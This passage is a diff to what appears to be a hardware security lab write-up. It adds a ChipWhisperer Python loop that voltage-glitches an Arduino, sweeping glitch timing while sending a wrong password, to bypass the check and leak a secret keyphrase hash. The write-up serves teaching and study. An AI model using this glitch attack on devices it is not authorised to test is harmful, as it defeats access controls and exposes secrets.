@@ -277,7 +277,110 @@ It is therefore essential to find the exact combination of glitch `repeat` and `
 
 #### Glitch loop
 
+ChipWhisperer provides a `GlitchController` class allowing us to easily iterate on a defined range of `repeat` and `ext_offset` values and classify the response as a `success`, `reset` or `normal` state.
 
+Before doing anything, we need to set our range of values and create a log file where every useful information will be stored. It will also allow to easily find a pattern using the shortcut `CTRL + F`.
+```python
+cw.set_all_log_levels(cw.logging.CRITICAL)
+
+gc.display_stats()
+
+repeat_range = 1, 20
+ext_offset_range = 1, 100
+gc.set_global_step(0.5)
+gc.set_range("repeat", *repeat_range)
+gc.set_range("ext_offset", *ext_offset_range)
+gc.set_step("ext_offset", 5)
+
+now_ts = datetime.datetime.now().strftime("%Y-%m-%d_%H.%M.%S")
+log_path = results_dir / f"attack_log_{now_ts}.txt"
+
+with open(log_path, "w", encoding="utf-8") as logf:
+    logf.write(f"Glitch run started: {datetime.datetime.now().isoformat()}\n")
+    logf.write(f"Parameters: repeat range {repeat_range}, ext_offset range {ext_offset_range}\n")
+    logf.write("="*60 + "\n\n")
+
+    ...
+```
+
+Directly use the `GlitchController` to loop to all those values combination.
+
+Considering Voltage Glitching gives probabilistic results, it is a good practice to try several time the same combination.
+
+The core mechanism rely on arming the scope, then writing the password to the Arduino, and then capturing the trigger signal.
+```python
+    ...
+
+    for glitch_setting in gc.glitch_values():
+        repeat_val, ext_offset_val = glitch_setting[0], glitch_setting[1]
+        scope.glitch.repeat = repeat_val # The glitch will be inserted for roughly 8.3ns * scope.glitch.repeat
+        scope.glitch.ext_offset = ext_offset_val # The glitch will be inserted at roughly 8.3ns * scope.glitch.ext_offset
+
+        # metadata header for this parameter combination
+        header = f"[{datetime.datetime.now().isoformat()}] Trying repeat={repeat_val}, ext_offset={ext_offset_val}\n"
+        logf.write(header)
+
+        try:
+            with serial.Serial(SERIAL_PORT, BAUDRATE, timeout=.1) as ser:
+                for attempt in range(1, 6):
+                    attempt_header = f"\tAttempt {attempt} - time {datetime.datetime.now().isoformat()}\n"
+                    logf.write(attempt_header)
+                    
+                    scope.arm() # Turn ON ARM LED & wait for trigger signal
+                    
+                    # Send a wrong password which makes Arduino code send the trigger
+                    ser.write(b"password\n") # Sends : >> ACCESS DENIED
+                    # ser.write(b"\n") # Sends : No input. Enter password:
+                    
+                    ret = scope.capture() # disarm the scope & return a timeout if no trigger was found since arm
+            
+                    if ret:
+                        msg = "\tTimeout - no trigger -> Reset\n"
+                        logf.write(msg)
+                        reset_arduino(scope)
+                        gc.add("reset", (repeat_val, ext_offset_val))
+                    else:
+                        # Read all response lines
+                        lines = ser.readlines()
+                        decoded_lines = decode_lines(lines)
+                        for dl in decoded_lines:
+                            logf.write(f"\t  {dl}\n")
+                        
+                        if len(lines) == 0:
+                            msg = "\tNothing received -> Reset\n"
+                            logf.write(msg)
+                            reset_arduino(scope)
+                            gc.add("reset", (repeat_val, ext_offset_val))
+                        else:
+                            if is_success_response(decoded_lines): # If response is not an access denied message
+                                gc.add("success", (repeat_val, ext_offset_val))
+                                success_msg = f"\tSUCCESS for repeat={repeat_val}, ext_offset={ext_offset_val} (attempt {attempt})\n"
+                                print(success_msg.strip())
+                                logf.write(success_msg)
+                                for line in decoded_lines:
+                                    print(f"\t{line}")
+                                break # Start with new repeat & ext_offset values
+                            else:
+                                gc.add("normal", (repeat_val, ext_offset_val))
+        except Exception as e:
+            # Log any exceptions (serial errors, etc.)
+            err_msg = f"  Exception while opening/using serial: {e}\n"
+            print(err_msg.strip())
+            logf.write(err_msg)
+
+    logf.write("\n" + "="*60 + "\n")
+    logf.write(f"Glitch run finished: {datetime.datetime.now().isoformat()}\n")
+                
+cw.set_all_log_levels(cw.logging.WARNING)
+
+print(f"Saved log file to: {log_path}")
+```
+
+If the trigger was not detected, it informs a timeout occured, reset the Arduino, and add it to the `reset` category.
+Then, we read the response and decode it, and based on the response readed it do one of the following:
+- If nothing got received, reset the Arduino and add it to the `reset` category, as there must have been a serial problem
+- If all lines of the response have one of the known failure keywords (`>> ACCESS DENIED` message), add it to the `normal` category.
+- If any line of the response does not have any of the known failure keywords, it must be the secret keyphrase hash, so we add it to the `success` category.
 
 ### Results
 
